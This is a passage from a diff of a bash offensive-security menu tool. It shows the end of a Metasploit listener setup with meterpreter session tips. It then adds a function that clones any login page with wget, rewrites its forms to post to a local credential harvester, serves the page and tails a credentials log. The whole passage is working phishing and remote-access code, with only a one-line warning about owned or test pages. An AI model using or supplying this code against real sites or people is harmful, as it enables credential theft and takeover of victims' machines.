+exploit -j
+EOF
+  mk_pane root "msfconsole -q -r /tmp/handler.rc"
+  good "listener up in pane [root] — run the payload on the target and a session opens"
+  info "meterpreter session tips: sysinfo · shell · screenshot · download file"
+  read -p "  press enter"
+}
+
+# --- 24) clone a site --------------------------------------------
+clone_site() {
+  title "CLONE A SITE — TEMPLATE FROM ANY URL"
+  ensure_harvester
+  warn "clone pages YOU own / test pages only — never real brands for real victims"
+  ask "URL of the page to clone (e.g. http://192.168.0.1/login)" ; URL="${REPLY}"
+  ask "template name [clone1]" ; NAME="${REPLY:-clone1}"
+  ask "port to serve on [${SRVPORT:-8080}]" ; PORT="${REPLY:-${SRVPORT:-8080}}"
+  DIR=~/phishlab/clones/$NAME
+  rm -rf "$DIR"; mkdir -p "$DIR"
+  info "cloning $URL ..."
+  wget -q -k -p -np -nH -P "$DIR" "$URL" 2>&1 | tail -1
+  # find the page + rewrite the form so it POSTs to our harvester
+  PAGE=$(find "$DIR" -name "*.html" -o -name "*.htm" -o -name "*.php" 2>/dev/null | head -1)
+  if [ -z "$PAGE" ]; then
+    warn "no html page cloned — the site may block bots"
+  else
+    info "cloned: $PAGE"
+    python3 - "$PAGE" << 'PYEOF'
+import sys, re
+p = sys.argv[1]
+html = open(p, encoding="utf-8", errors="ignore").read()
+# point every form at our local harvester
+html2 = re.sub(r'<form[^>]*>', lambda m: '<form method="POST" action="/">', html, flags=re.I)
+if html2 != html:
+    open(p, "w", encoding="utf-8").write(html2)
+    print("form action rewritten -> local harvester")
+else:
+    print("no form found — page cloned as-is")
+PYEOF
+    cp "$PAGE" ~/phishlab/index.html
+    pkill -f "server.py $PORT" 2>/dev/null
+    nohup python3 ~/phishlab/server.py $PORT >/dev/null 2>&1 &
+    good "clone live on http://127.0.0.1:$PORT — form submits to the harvester"
+    info "creds log: tail -f ~/phishlab/creds.log  (already tailing in pane root)"
+    mk_pane root "tail -f ~/phishlab/creds.log"
+    ask "customise the HTML now? [y/N] (opens nano)" ; ED="$(echo ${REPLY:-n} | tr A-Z a-z)"
+    if [ "$ED" = "y" ]; then
+      export DISPLAY=:0 XAUTHORITY=$HOME/.Xauthority 2>/dev/null
+      tmux send-keys -t root "nano ~/phishlab/index.html" Enter
+      info "nano open in pane root — save with ctrl+x then y"
+    fi
+  fi
+  read -p "  press enter"
+}
+
+# --- entry ------------------------------------------------------
+menu_loop
